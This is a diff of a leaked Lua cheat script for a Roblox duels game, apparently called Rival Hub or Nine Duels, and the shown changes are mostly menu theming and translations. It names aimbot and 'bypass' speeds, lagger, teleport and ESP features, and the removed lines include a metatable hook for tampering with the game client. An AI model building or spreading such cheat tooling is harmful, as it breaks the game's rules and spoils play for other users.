@@ -1,8 +1,24 @@
-local mainOriginalPosition = nil
-local applySpeedNow
-local triggerInstaReset
-local fovToggleSetter
-local setShinyVisual
+---- leaked by .gg/source
+
+if _G.RivalHubRunning then
+    warn("[Nine Duels] Instancia previa detectada. Limpiando UI anterior...")
+    pcall(function()
+        local cg = game:GetService("CoreGui")
+        for _, name in ipairs({"RivalHub", "RivalHubMobilePanel", "NineDuels", "NineDuelsMobilePanel", "MVP", "MVPMobilePanel"}) do
+            local old = cg:FindFirstChild(name)
+            if old then old:Destroy() end
+        end
+        local pg = game:GetService("Players").LocalPlayer and game:GetService("Players").LocalPlayer:FindFirstChild("PlayerGui")
+        if pg then
+            for _, name in ipairs({"RivalHub", "RivalHubMobilePanel", "NineDuels", "NineDuelsMobilePanel"}) do
+                local old = pg:FindFirstChild(name)
+                if old then old:Destroy() end
+            end
+        end
+    end)
+end
+_G.RivalHubRunning = false
+_G.__RivalHubMainOriginalPos = nil
 
 local Players = game:GetService("Players")
 local RunService = game:GetService("RunService")
@@ -10,124 +26,160 @@ local UIS = game:GetService("UserInputService")
 local TS = game:GetService("TweenService")
 local Lighting = game:GetService("Lighting")
 local HS = game:GetService("HttpService")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
 local Workspace = game:GetService("Workspace")
 
 local LP = Players.LocalPlayer
 if not LP then
-    local waitStart = tick()
-    repeat
-        task.wait(0.1)
-        LP = Players.LocalPlayer
-    until LP or tick() - waitStart > 15
+    local _lpConn
+    _lpConn = Players.PlayerAdded:Connect(function(p) LP = p end)
+    local _t0 = tick()
+    while not LP and tick() - _t0 < 15 do task.wait(0.1) end
+    if _lpConn then _lpConn:Disconnect() end
 end
 if not LP then
+    warn("[Rival Hub] LocalPlayer no disponible en 15s. Abortando.")
     return
 end
 
 local pgui = LP:WaitForChild("PlayerGui", 20)
 if not pgui then
+    warn("[Rival Hub] PlayerGui no cargó en 20s. Abortando.")
     return
 end
 
-do
-    local oldConns = rawget(_G, "__ORSConns")
-    if type(oldConns) == "table" then
-        for _, conn in ipairs(oldConns) do pcall(function() conn:Disconnect() end) end
-        table.clear(oldConns)
+local camera = Workspace.CurrentCamera
+
+local SoundService = game:GetService("SoundService")
+
+local MVP_REDRUM_URL = "https://file.garden/algLafWA1jk8WMfK/redrum_spotdown.org%202.mp3"
+local MVP_REDRUM_FILE = "mvp_redrum.mp3"
+local mvpRedrumAsset = nil
+local mvpFullRedrumSound = nil
+local mvpMusicRequest = 0
+local mvpMusicRefreshers = {}
+
+local function getMVPRedrumAsset()
+    if mvpRedrumAsset then return mvpRedrumAsset end
+
+    local assetLoader = getcustomasset or getsynasset
+    if type(assetLoader) ~= "function" or type(writefile) ~= "function" then
+        return nil, "custom asset functions unavailable"
     end
 
-    local oldThreads = rawget(_G, "__ORSThreads")
-    if type(oldThreads) == "table" then
-        local current = coroutine.running()
-        for _, thread in ipairs(oldThreads) do
-            if thread ~= current and coroutine.status(thread) ~= "dead" then pcall(task.cancel, thread) end
-        end
-        table.clear(oldThreads)
+    local exists = false
+    if type(isfile) == "function" then
+        local okExists, result = pcall(isfile, MVP_REDRUM_FILE)
+        exists = okExists and result == true
     end
 
-    local oldHook = rawget(_G, "__ORSHook")
-    if type(oldHook) == "table" then
-        oldHook.state.active = false
-        pcall(function()
-            local mt = oldHook.mt
-            if mt.__index == oldHook.hookIndex and mt.__newindex == oldHook.hookNewIndex then
-                setreadonly(mt, false)
-                mt.__index = oldHook.oldIndex
-                mt.__newindex = oldHook.oldNewIndex
-                setreadonly(mt, true)
-            end
+    if not exists then
+        local okDownload, data = pcall(function()
+            return game:HttpGet(MVP_REDRUM_URL)
         end)
-    end
-
-    _G.__ORSConns = {}
-    _G.__ORSThreads = {}
-    _G.__ORSHook = nil
-end
-
-do
-    local names = {"ORS_DUELS", "ORS_DUELS", "ORSMobilePanel", "ORSInstaResetButton", "ORSESPLine", "ORSAutoGrabBar"}
-    local okCore, coreGui = pcall(function() return game:GetService("CoreGui") end)
-    for _, name in ipairs(names) do
-        if okCore and coreGui then
-            local ok, old = pcall(function() return coreGui:FindFirstChild(name) end)
-            if ok and old then pcall(function() old:Destroy() end) end
+        if not okDownload or type(data) ~= "string" or #data < 256 then
+            return nil, "could not download redrum"
         end
-        local oldPlayerGui = pgui and pgui:FindFirstChild(name)
-        if oldPlayerGui then pcall(function() oldPlayerGui:Destroy() end) end
-    end
-end
 
-do
-    local character = LP.Character
-    if character then
-        for _, descendant in ipairs(character:GetDescendants()) do
-            if descendant:GetAttribute("_ORSSpeed") or descendant.Name == "ORSSpeedIndicator" then
-                pcall(function() descendant:Destroy() end)
-            end
+        local okWrite = pcall(writefile, MVP_REDRUM_FILE, data)
+        if not okWrite then
+            return nil, "could not save redrum"
         end
     end
+
+    local okAsset, asset = pcall(assetLoader, MVP_REDRUM_FILE)
+    if not okAsset or type(asset) ~= "string" or asset == "" then
+        return nil, "could not create redrum asset"
+    end
+
+    mvpRedrumAsset = asset
+    return asset
 end
 
-pcall(function()
-    local character = LP.Character
-    local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-    if humanoid then humanoid.AutoRotate = true end
-end)
+local function makeMVPRedrumSound(startAt, name)
+    local asset, err = getMVPRedrumAsset()
+    if not asset then
+        warn("[MVP Music] " .. tostring(err))
+        return nil
+    end
 
-local function hubConnect(signal, handler)
-    local conn = signal:Connect(function(...)
-        pcall(handler, ...)
+    local sound = Instance.new("Sound")
+    sound.Name = name or "MVPRedrum"
+    sound.SoundId = asset
+    sound.Volume = 1
+    sound.Looped = false
+    sound.Parent = SoundService
+
+    local startPosition = math.max(0, tonumber(startAt) or 0)
+    pcall(function() sound.TimePosition = startPosition end)
+    pcall(function() sound:Play() end)
+
+    task.spawn(function()
+        local startedWaiting = tick()
+        while sound.Parent and not sound.IsLoaded and tick() - startedWaiting < 8 do
+            task.wait(0.05)
+        end
+        if sound.Parent then
+            pcall(function()
+                sound.TimePosition = startPosition
+                if not sound.Playing then sound:Play() end
+            end)
+        end
     end)
-    local list = _G.__ORSConns
-    list[#list + 1] = conn
-    if #list % 128 == 0 then
-        local kept = {}
-        for _, c in ipairs(list) do
-            local ok, alive = pcall(function() return c.Connected end)
-            if ok and alive then kept[#kept + 1] = c end
-        end
-        _G.__ORSConns = kept
-    end
-    return conn
+
+    return sound
 end
 
-local function hubSpawn(fn, ...)
-    local thread = task.spawn(fn, ...)
-    local list = _G.__ORSThreads
-    list[#list + 1] = thread
-    if #list % 128 == 0 then
-        local kept = {}
-        for _, th in ipairs(list) do
-            if coroutine.status(th) ~= "dead" then kept[#kept + 1] = th end
-        end
-        _G.__ORSThreads = kept
+local function stopMVPFullRedrum()
+    mvpMusicRequest = mvpMusicRequest + 1
+    if mvpFullRedrumSound then
+        pcall(function() mvpFullRedrumSound:Stop() end)
+        pcall(function() mvpFullRedrumSound:Destroy() end)
+        mvpFullRedrumSound = nil
     end
-    return thread
+end
+
+
+_G.RivalHubRunning = true
+_G.RivalHubSession = (_G.RivalHubSession or 0) + 1
+local _mySession = _G.RivalHubSession
+
+-- Intro disabled: the hub opens directly without splash animation or sound.
+do
+    -- Intentionally empty.
+end
+
+local RIVALHUB_LANGUAGE = "en"
+
+local RIVALHUB_TRANSLATIONS = {
+    es = { ["RESET ALL SETTINGS"]="RESTABLECER TODO", ["SETTINGS RESET"]="AJUSTES RESTABLECIDOS", ["CONFIRM?"]="¿CONFIRMAR?", ["ERROR"]="ERROR", ["RESET"]="RESTABLECER", ["Keybinds"]="TECLAS", ["Carry Mode"]="MODO CARGAR", ["Lagger Mode"]="MODO LAG", ["Auto Left"]="AUTO IZQUIERDA", ["Auto Right"]="AUTO DERECHA", ["Auto Bat"]="AUTO BATE", ["TP Down"]="TP ABAJO", ["Drop Brainrot"]="SOLTAR BRAINROT", ["Hide GUI"]="OCULTAR MENÚ", ["Normal Speed"]="VELOCIDAD NORMAL", ["Carry Speed"]="VELOCIDAD CARGAR", ["Current Mode"]="MODO ACTUAL", ["ACTIVATE"]="ACTIVAR" },
+    pt = { ["RESET ALL SETTINGS"]="REDEFINIR TUDO", ["SETTINGS RESET"]="CONFIGURAÇÕES REDEFINIDAS", ["CONFIRM?"]="CONFIRMAR?", ["ERROR"]="ERRO", ["RESET"]="REDEFINIR", ["Keybinds"]="TECLAS", ["Carry Mode"]="MODO CARREGAR", ["Auto Left"]="AUTO ESQUERDA", ["Auto Right"]="AUTO DIREITA", ["Hide GUI"]="OCULTAR MENU", ["Normal Speed"]="VELOCIDADE NORMAL", ["Carry Speed"]="VELOCIDADE CARREGAR", ["ACTIVATE"]="ATIVAR" },
+    fr = { ["RESET ALL SETTINGS"]="RÉINITIALISER", ["SETTINGS RESET"]="PARAMÈTRES RÉINITIALISÉS", ["CONFIRM?"]="CONFIRMER ?", ["ERROR"]="ERREUR", ["RESET"]="RÉINITIALISER", ["Keybinds"]="RACCOURCIS", ["Carry Mode"]="MODE PORTER", ["Auto Left"]="AUTO GAUCHE", ["Auto Right"]="AUTO DROITE", ["Hide GUI"]="MASQUER LE MENU", ["Normal Speed"]="VITESSE NORMALE", ["Carry Speed"]="VITESSE PORTER", ["ACTIVATE"]="ACTIVER" },
+    de = { ["RESET ALL SETTINGS"]="ALLES ZURÜCKSETZEN", ["SETTINGS RESET"]="EINSTELLUNGEN ZURÜCKGESETZT", ["CONFIRM?"]="BESTÄTIGEN?", ["ERROR"]="FEHLER", ["RESET"]="ZURÜCKSETZEN", ["Keybinds"]="TASTEN", ["Carry Mode"]="TRAGEMODUS", ["Auto Left"]="AUTO LINKS", ["Auto Right"]="AUTO RECHTS", ["Hide GUI"]="MENÜ AUSBLENDEN", ["Normal Speed"]="NORMALE GESCHWINDIGKEIT", ["Carry Speed"]="TRAGEGESCHWINDIGKEIT", ["ACTIVATE"]="AKTIVIEREN" },
+}
+
+local function localizeRivalHubInterface(root)
+    local dictionary = RIVALHUB_TRANSLATIONS[RIVALHUB_LANGUAGE]
+    if not dictionary or not root then return end
+    for _, object in ipairs(root:GetDescendants()) do
+        if object:IsA("TextLabel") or object:IsA("TextButton") then
+            local source = object:GetAttribute("RivalHubSourceText") or object.Text
+            object:SetAttribute("RivalHubSourceText", source)
+            local translated = dictionary[source]
+            if translated then object.Text = translated end
+        end
+    end
+end
+
+local function rivalHubTranslate(source)
+    local dictionary = RIVALHUB_TRANSLATIONS[RIVALHUB_LANGUAGE]
+    return (dictionary and dictionary[source]) or source
 end
 
 local _tick          = tick
 local _clamp         = math.clamp
 local _floor         = math.floor
+local _abs           = math.abs
 local _huge          = math.huge
 local _sqrt          = math.sqrt
 local _V3new         = Vector3.new
@@ -160,94 +212,198 @@ local function waitForCharReady(char, timeout)
     return true
 end
 
-local NS, CS, LAGGER_SPEED, LAGGER_CARRY_SPEED = 60, 29, 15, 24.5
-local AIMBOT_SPEED, speedMode, laggerToggled, laggerCarryToggled, lastMoveDir, movementLoop, MOVE_KEYS, autoBatEnabled, autoLeftEnabled, autoRightEnabled, dropActive, CONFIG, getActiveMoveSpeed, refreshSpeedModeLabel, resetMovementState, toggleCarryMode, toggleLaggerCycle, setLaggerNormalMode, setLaggerCarryMode, setupMovementAndIndicators, autoSwingEnabled, findBat, ensureBatEquipped
+NS = 60
+CS = 29
+LAGGER_SPEED = 15
+LAGGER_CARRY_SPEED = 24.5
 MEDUSA_COOLDOWN = 25
-autoSwingEnabled = false
-local CONFIG_FILE = "ORS_" .. tostring(LP.UserId) .. ".json"
+BAT_AIMBOT_SPEED = 55
+BYPASS_AIMBOT_SPEED = 55
+local State = {
+    bypassBatEnabled = false,
+    bypassBatSpeed = BYPASS_AIMBOT_SPEED,
+}
+CONFIG_FILE = "NineDuels_" .. tostring(LP.UserId) .. ".json"
+BAT_V2_HIT_DIST = 4.5
 _isDraggingButton = false
 
+backgroundIndex = 1
+backgroundImages = {"82663575615996", "118113342284776", "104386442898476", "139373696666528"}
+MVPUI = {effects = true, animated = {}, cards = {}, tweens = {}, backgroundRevision = 0}
+useVenixCarryEngine = false
+
+backgroundImageTransparency = 0
+backgroundMode = "Background 1"
+backgroundSelectorLabel = nil
+miniBackgroundImage = nil
 floatingButtonScale = 1
 _floatingUIScales = {}
 
--- OR'S DUELS visual customization
-local ORS_BACKGROUND_IMAGES = {
-    "105543452376246",
-    "98380324189575",
-    "106167769407116",
-    "119002182346904",
+TPBatState = TPBatState or {
+    enabled = false,
+    connection = nil,
+    hitCooldown = false,
+    antiDieConnections = {},
 }
-local orsBackgroundIndex = 0 -- 0 = OFF
-local orsBackgroundButtons = true
-local orsMobileButtonsEnabled = true
-local orsButtonType = "Default" -- Default / Square / Circle
-local orsBackgroundImage = nil
+TPBatState.enabled = false
 
-local function orsGetBackgroundAsset()
-    if orsBackgroundIndex <= 0 then return nil end
-    return "rbxassetid://" .. tostring(ORS_BACKGROUND_IMAGES[orsBackgroundIndex])
-end
-
-local function orsApplyBackground()
-    if not main or not orsBackgroundImage then return end
-    local asset = orsGetBackgroundAsset()
-    orsBackgroundImage.Image = asset or ""
-    orsBackgroundImage.Visible = asset ~= nil
-end
-
-local function orsApplyButtonType()
-    local radius = 12
-    if orsButtonType == "Square" then
-        radius = 3
-    elseif orsButtonType == "Circle" then
-        radius = 23
+function applyBackgroundMode(mode)
+    if mode == "None" then
+        backgroundMode = "None"
+        backgroundIndex = 1
+    else
+        local n = tonumber(string.match(tostring(mode), "^Background%s+(%d+)$")) or backgroundIndex
+        backgroundIndex = _clamp(_floor(n), 1, #backgroundImages)
+        backgroundMode = "Background " .. backgroundIndex
     end
-    if MobilePanel then
-        for _, button in ipairs(MobilePanel:GetChildren()) do
-            if button:IsA("TextButton") then
-                local corner = button:FindFirstChildOfClass("UICorner")
-                if corner then corner.CornerRadius = UDim.new(0, radius) end
-            end
+    MVPUI.backgroundRevision = MVPUI.backgroundRevision + 1
+    local revision = MVPUI.backgroundRevision
+    if main then
+        main.BackgroundColor3 = Color3.fromRGB(6, 14, 32)
+        main.BackgroundTransparency = 0
+        local bg = main:FindFirstChild("BackgroundImage")
+        local veil = main:FindFirstChild("BackgroundVeil")
+        local overlay = main:FindFirstChild("BackgroundIncoming")
+        if overlay then overlay:Destroy() end
+        if MVPUI.backgroundTween then
+            pcall(function() MVPUI.backgroundTween:Cancel() end)
+            MVPUI.backgroundTween = nil
+        end
+
+        if bg then
+            local hasImage = backgroundMode ~= "None"
+            local asset = "rbxassetid://" .. tostring(backgroundImages[backgroundIndex] or backgroundImages[1])
+            bg.Visible = hasImage
+            bg.ZIndex = 1
+            bg.Image = asset
+            bg.ImageTransparency = hasImage and 0 or 1
+            bg.BackgroundTransparency = 1
+        end
+
+        -- Keep the dark veil behind all controls. A higher ZIndex here covered
+        -- the artwork and made the selected background look completely black.
+        if veil then
+            veil.Visible = backgroundMode ~= "None"
+            veil.ZIndex = 1
+            veil.BackgroundTransparency = 0.78
         end
     end
-end
-
-local function orsApplyButtonArtwork()
-    if not MobilePanel then return end
-    local asset = orsGetBackgroundAsset()
-    for _, button in ipairs(MobilePanel:GetChildren()) do
-        if button:IsA("TextButton") then
-            local artwork = button:FindFirstChild("ORSButtonArtwork")
-            if artwork then
-                artwork.Image = asset or ""
-                artwork.Visible = orsBackgroundButtons and asset ~= nil
-            end
-        end
+    if MVPUI.art and MVPUI.art.Parent then
+        MVPUI.art.Image = "rbxassetid://" .. backgroundImages[backgroundIndex]
+        MVPUI.art.Visible = backgroundMode ~= "None"
     end
-end
-
-local function orsApplyMobileButtons()
-    if MobilePanel then
-        MobilePanel.Enabled = orsMobileButtonsEnabled and not hideButtonsEnabled
+    if miniBackgroundImage then miniBackgroundImage.Visible = false end
+    if backgroundSelectorLabel then backgroundSelectorLabel.Text = backgroundMode end
+    if _G.__MVPPingLaggerRefreshBackground then pcall(_G.__MVPPingLaggerRefreshBackground) end
+    if MVPUI.refreshMobileButtonBackgrounds then pcall(MVPUI.refreshMobileButtonBackgrounds) end
+    if MVPUI.progressArtwork then
+        MVPUI.progressArtwork.Image = "rbxassetid://" .. tostring(backgroundImages[backgroundIndex] or backgroundImages[1])
+        MVPUI.progressArtwork.Visible = backgroundButtonsEnabled
+    end
+    for _, card in ipairs(MVPUI.cards) do
+        if card.Parent then
+            local selected = card:GetAttribute("BackgroundMode") == backgroundMode
+            local stroke = card:FindFirstChildOfClass("UIStroke")
+            if stroke then stroke.Transparency = selected and 0 or 0.72 end
+            local badge = card:FindFirstChild("Selected")
+            if badge then badge.Visible = selected end
+        end
     end
 end
 
 local COLOR_THEMES = {
-    ["Silver"] = Color3.fromRGB(220, 220, 220),
-    ["White"] = Color3.fromRGB(220, 220, 220),
-    ["Ash"] = Color3.fromRGB(180, 180, 180),
-    ["Graphite"] = Color3.fromRGB(140, 140, 140),
+    ["Orange"] = Color3.fromRGB(230, 230, 235),
+    ["Gray"] = Color3.fromRGB(200, 200, 210),
+    ["White"] = Color3.fromRGB(245, 245, 250),
+    ["Blue"] = Color3.fromRGB(55, 145, 255),
 }
 
-currentColorTheme = "Silver"
-selectedColor = COLOR_THEMES["Silver"]
+RIVAL_TITLE_THEMES = {
+    ["Orange"] = { top = Color3.fromRGB(255, 245, 227), bottom = Color3.fromRGB(229, 181, 118) },
+    ["Blue"]  = { top = Color3.fromRGB(40, 150, 255),  bottom = Color3.fromRGB(160, 210, 255) },
+    ["Red"]   = { top = Color3.fromRGB(255, 70, 70),   bottom = Color3.fromRGB(215, 215, 215) },
+    ["Green"] = { top = Color3.fromRGB(50, 220, 110),  bottom = Color3.fromRGB(200, 240, 210) },
+    ["Black"] = { top = Color3.fromRGB(35, 35, 40),    bottom = Color3.fromRGB(115, 115, 125) },
+    ["Gray"]  = { top = Color3.fromRGB(200, 200, 200), bottom = Color3.fromRGB(120, 120, 130) },
+}
+currentRivalTitleTheme = "Blue"
+scriptLogoRef = nil
+rivalTitleSelectorLabel = nil
 
-function getThemeColor() return selectedColor end
+function applyRivalTitleTheme(themeName)
+    local t = RIVAL_TITLE_THEMES[themeName]
+    if not t then return end
+    currentRivalTitleTheme = themeName
+    if scriptLogoRef then
+        local grad = scriptLogoRef:FindFirstChildOfClass("UIGradient")
+        if grad then
+            grad.Color = ColorSequence.new({
+                ColorSequenceKeypoint.new(0, t.top),
+                ColorSequenceKeypoint.new(1, t.bottom),
+            })
+        end
+    end
+    if rivalTitleSelectorLabel then
+        rivalTitleSelectorLabel.Text = themeName
+    end
+    if saveAllSettings then pcall(saveAllSettings) end
+end
+
+currentColorTheme = "Blue"
+selectedColor = COLOR_THEMES["Blue"]
+
+function getThemeColor() return Color3.fromRGB(55, 150, 255) end
+
+function rivalHubGradient(c)
+    return ColorSequence.new({
+        ColorSequenceKeypoint.new(0.00, c:Lerp(Color3.new(1,1,1), 0.55)),
+        ColorSequenceKeypoint.new(0.45, c),
+        ColorSequenceKeypoint.new(1.00, c:Lerp(Color3.new(0,0,0), 0.35)),
+    })
+end
+
+function rivalHubGradientSoft(c)
+    return ColorSequence.new({
+        ColorSequenceKeypoint.new(0.00, c:Lerp(Color3.new(1,1,1), 0.75)),
+        ColorSequenceKeypoint.new(0.50, c:Lerp(Color3.new(1,1,1), 0.25)),
+        ColorSequenceKeypoint.new(1.00, c:Lerp(Color3.new(0,0,0), 0.15)),
+    })
+end
+
+function rivalHubGradientDark(c)
+    return ColorSequence.new({
+        ColorSequenceKeypoint.new(0.00, c:Lerp(Color3.fromRGB(0,0,0), 0.35)),
+        ColorSequenceKeypoint.new(0.55, c:Lerp(Color3.fromRGB(0,0,0), 0.65)),
+        ColorSequenceKeypoint.new(1.00, c:Lerp(Color3.fromRGB(0,0,0), 0.80)),
+    })
+end
+
+function applyRivalHubGradientToLabel(label, c)
+    if not label then return end
+    local grad = label:FindFirstChildOfClass("UIGradient")
+    if not grad then
+        grad = Instance.new("UIGradient", label)
+    end
+    grad.Rotation = 0
+    grad.Color = rivalHubGradient(c)
+end
 
 local _lastThemeUpdate = 0
 local _lastThemeColor = nil
-local refreshESPThemeColors
 
+function applyColorTheme(themeName)
+    local color = COLOR_THEMES[themeName]
+    if not color then return end
+    currentColorTheme = themeName
+    selectedColor = color
+    updateAllUIThemeColors(color)
+    saveAllSettings()
+end
+
+_uicStroke = nil
+_uicAvatarStroke = nil
+_uicHandle = nil
+_uicLine = nil
 
 function updateAllUIThemeColors(color)
     local now = _tick()
@@ -255,17 +411,117 @@ function updateAllUIThemeColors(color)
     _lastThemeUpdate = now
     _lastThemeColor = color
 
+    if progressFill then
+        -- Mantener gris brillante (no cambiar por tema)
+        progressFill.BackgroundColor3 = Color3.fromRGB(220, 222, 230)
+        local grad = progressFill:FindFirstChildOfClass("UIGradient")
+        if grad and not progressFill:FindFirstChild("ShineOverlay") then
+            grad.Color = ColorSequence.new({
+                ColorSequenceKeypoint.new(0.00, Color3.fromRGB(245, 246, 250)),
+                ColorSequenceKeypoint.new(0.25, Color3.fromRGB(200, 205, 215)),
+                ColorSequenceKeypoint.new(0.48, Color3.fromRGB(255, 255, 255)),
+                ColorSequenceKeypoint.new(0.72, Color3.fromRGB(175, 180, 190)),
+                ColorSequenceKeypoint.new(1.00, Color3.fromRGB(145, 150, 160)),
+            })
+            grad.Rotation = 0
+        end
+    end
+    if pbFrame then
+        local border = pbFrame:FindFirstChild("OuterStroke")
+        if border then border.Color = Color3.fromRGB(165, 165, 175) end
+        local fpsNeon = pbFrame:FindFirstChild("FPSNeon", true)
+        if fpsNeon then fpsNeon.TextColor3 = Color3.fromRGB(0, 0, 0) end
+        local pingNeon = pbFrame:FindFirstChild("PingNeon", true)
+        if pingNeon then pingNeon.TextColor3 = Color3.fromRGB(0, 0, 0) end
+        local divider = pbFrame:FindFirstChild("Divider", true)
+        if divider and divider:IsA("Frame") then divider.BackgroundColor3 = color end
+    end
+
+    if MVPUI.speedStroke and MVPUI.speedStroke.Parent then MVPUI.speedStroke.Color = color end
+    if MVPUI.discordLabel and MVPUI.discordLabel.Parent then MVPUI.discordLabel.TextColor3 = color end
+
+    if _uicStroke then _uicStroke.Color = color end
+    if _uicAvatarStroke then _uicAvatarStroke.Color = color end
+    if _uicHandle then _uicHandle.TextColor3 = Color3.fromRGB(230, 230, 235) end
+    if _uicLine then _uicLine.BackgroundColor3 = color end
+
     local function searchAndUpdateText(parent)
         for _, child in ipairs(parent:GetDescendants()) do
             if child:IsA("TextLabel") then
+                if child.Name == "DiscordText" then
+                    child.TextColor3 = color
+                    local grad = child:FindFirstChildOfClass("UIGradient")
+                    if grad then
+                        grad.Color = ColorSequence.new({
+                            ColorSequenceKeypoint.new(0.00, color),
+                            ColorSequenceKeypoint.new(0.30, Color3.fromRGB(200,200,200)),
+                            ColorSequenceKeypoint.new(0.50, Color3.fromRGB(255,255,255)),
+                            ColorSequenceKeypoint.new(0.70, Color3.fromRGB(200,200,200)),
+                            ColorSequenceKeypoint.new(1.00, color),
+                        })
+                    end
+                elseif child.Name == "SpeedLabel" then
+                    local blue = Color3.fromRGB(85, 170, 255)
+                    child.TextColor3 = blue
+                    local grad = child:FindFirstChildOfClass("UIGradient")
+                    if grad then
+                        grad.Color = ColorSequence.new({
+                            ColorSequenceKeypoint.new(0.00, blue),
+                            ColorSequenceKeypoint.new(0.30, blue:Lerp(Color3.new(0.15,0.15,0.15), 0.25)),
+                            ColorSequenceKeypoint.new(0.50, blue:Lerp(Color3.new(1,1,1), 0.55)),
+                            ColorSequenceKeypoint.new(0.70, blue:Lerp(Color3.new(0.15,0.15,0.15), 0.25)),
+                            ColorSequenceKeypoint.new(1.00, blue),
+                        })
+                    end
+                end
             end
             if child:IsA("UIStroke") then
-                if child.Color == Color3.fromRGB(170, 35, 45) then child.Color = color end
+                if child.Color == Color3.fromRGB(180, 180, 190) then child.Color = color end
             end
         end
     end
     if gui then searchAndUpdateText(gui) end
-    if refreshESPThemeColors then refreshESPThemeColors(color) end
+    for _, tab in ipairs(tabButtons or {}) do
+        local active = tab:FindFirstChild("Underline") and tab.Underline.Visible
+        local underline = tab:FindFirstChild("Underline")
+        if underline then underline.BackgroundColor3 = color end
+        local stroke = tab:FindFirstChild("TabStroke")
+        if stroke then stroke.Color = color; stroke.Transparency = active and 0.42 or 1 end
+        tab.BackgroundColor3 = active and Color3.fromRGB(25, 90, 200) or Color3.fromRGB(8, 20, 45)
+        tab.BackgroundTransparency = active and 0.08 or 1
+        local caption = tab:FindFirstChild("Caption")
+        if caption then caption.TextColor3 = active and Color3.fromRGB(235, 235, 240) or Color3.fromRGB(140, 140, 150) end
+        if MVPUI.colorSectionIcon then MVPUI.colorSectionIcon(tab:FindFirstChild("SectionIcon"), active and color or Color3.fromRGB(144, 147, 150)) end
+    end
+    if _G.__RivalHubRefreshESPTheme then pcall(_G.__RivalHubRefreshESPTheme, color) end
+    if main then
+        local titleFrame = main:FindFirstChild("Frame")
+        if titleFrame then
+            for _, child in ipairs(titleFrame:GetDescendants()) do
+                if child:IsA("UIStroke") and child.Color == Color3.fromRGB(180, 180, 190) then
+                    child.Color = color
+                end
+            end
+        end
+    end
+    if colorSelectorLabel then
+        colorSelectorLabel.Text = currentColorTheme
+        colorSelectorLabel.TextColor3 = color
+    end
+
+    if _G._rivalHubStealSlide then
+        _G._rivalHubStealSlide.BackgroundColor3 = color
+        local sg = _G._rivalHubStealSlide:FindFirstChildOfClass("UIGradient")
+        if sg then sg.Color = rivalHubGradient(color) end
+        local ss = _G._rivalHubStealSlide:FindFirstChildOfClass("UIStroke")
+        if ss then ss.Color = color end
+    end
+
+    if miniBtn then
+        local stroke = miniBtn:FindFirstChild("MenuStroke") or miniBtn:FindFirstChildOfClass("UIStroke")
+        if stroke then stroke.Color = Color3.fromRGB(170, 170, 180) end
+        miniBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    end
 
     if MobilePanel then
         for _, btn in ipairs(MobilePanel:GetChildren()) do
@@ -276,236 +532,11 @@ function updateAllUIThemeColors(color)
     end
 end
 
-BODY_TYPE_ORDER = {"OFF", "WOMAN", "CLASSIC"}
-local BODY_TYPES = {
-    WOMAN = {bundle = 239, fallback = {Torso = 86499666, RightArm = 86499698,
-        LeftArm = 86499716, LeftLeg = 86499753, RightLeg = 86499793}},
-    CLASSIC = {scale = {BodyTypeScale = 0, BodyProportionScale = 0,
-        BodyHeightScale = 1, BodyWidthScale = 1, BodyDepthScale = 1,
-        HeadScale = 1}},
-}
-local BODY_SCALE_VALUES = {
-    "BodyDepthScale", "BodyHeightScale", "BodyWidthScale",
-    "HeadScale", "BodyProportionScale", "BodyTypeScale",
-}
-bodyTypeValue = "OFF"
-bodyTypeSelectorLabel = nil
-local setBodyType
-do
-    local originalDescriptions = setmetatable({}, {__mode = "k"})
-    local originalScales = setmetatable({}, {__mode = "k"})
-    local packageActive = false
-    local scaleToken = 0
-    local bodyTypeApplyToken = 0
-
-    local function captureOriginalBody(character)
-        local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-        if not humanoid then return end
-        if not originalDescriptions[character] then
-            local ok, description = pcall(function() return humanoid:GetAppliedDescription() end)
-            if ok and description then originalDescriptions[character] = description:Clone() end
-        end
-        if not originalScales[character] then
-            local scales = {}
-            for _, bname in ipairs(BODY_SCALE_VALUES) do
-                local value = humanoid:FindFirstChild(bname)
-                if value then scales[bname] = value.Value end
-            end
-            originalScales[character] = scales
-        end
-    end
-
-    local function getOriginalBodyDescription(character)
-        local saved = originalDescriptions[character]
-        if saved then return saved:Clone() end
-        local ok, description = pcall(function()
-            return Players:GetHumanoidDescriptionFromUserId(LP.UserId)
-        end)
-        if ok and description then return description end
-        return nil
-    end
-
-    local function writeBodyScales(character, scales)
-        local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-        if not humanoid or not scales then return end
-        for bname, target in pairs(scales) do
-            local value = humanoid:FindFirstChild(bname)
-            if value and value:IsA("NumberValue") and value.Value ~= target then
-                pcall(function() value.Value = target end)
-            end
-        end
-    end
-
-    local function watchBodyScales(character, scales)
-        scaleToken = scaleToken + 1
-        local token = scaleToken
-        hubSpawn(function()
-            while token == scaleToken and character.Parent do
-                writeBodyScales(character, scales)
-                task.wait(0.5)
-            end
-        end)
-    end
-
-    local function restoreBodyScales(character)
-        scaleToken = scaleToken + 1
-        writeBodyScales(character, originalScales[character])
-    end
-
-    local function resolveBodyPackageParts(spec)
-        local result = {}
-        for property, id in pairs(spec.fallback or {}) do result[property] = id end
-        if not spec.bundle then return result end
-        local ok, details = pcall(function()
-            return game:GetService("AssetService"):GetBundleDetailsAsync(spec.bundle)
-        end)
-        if ok and type(details) == "table" then
-            local valid = {Torso = true, RightArm = true, LeftArm = true,
-                LeftLeg = true, RightLeg = true}
-            for _, item in ipairs(details.Items or {}) do
-                local property = tostring(item.AssetType or ""):gsub("^Enum%.AvatarAssetType%.", "")
-                if valid[property] and item.Id then result[property] = item.Id end
-            end
-        end
-        return result
-    end
-
-    local BODY_SWAPPABLE = {
-        {"UpperTorso", Enum.BodyPartR15.UpperTorso},
-        {"LowerTorso", Enum.BodyPartR15.LowerTorso},
-        {"LeftUpperLeg", Enum.BodyPartR15.LeftUpperLeg},
-        {"LeftLowerLeg", Enum.BodyPartR15.LeftLowerLeg},
-        {"LeftFoot", Enum.BodyPartR15.LeftFoot},
-        {"RightUpperLeg", Enum.BodyPartR15.RightUpperLeg},
-        {"RightLowerLeg", Enum.BodyPartR15.RightLowerLeg},
-        {"RightFoot", Enum.BodyPartR15.RightFoot},
-    }
-
-    local function buildBodyRig(description)
-        local ok, rig = pcall(function()
-            return Players:CreateHumanoidModelFromDescriptionAsync(description, Enum.HumanoidRigType.R15)
-        end)
-        if not ok or not rig then
-            ok, rig = pcall(function()
-                return Players:CreateHumanoidModelFromDescription(description, Enum.HumanoidRigType.R15)
-            end)
-        end
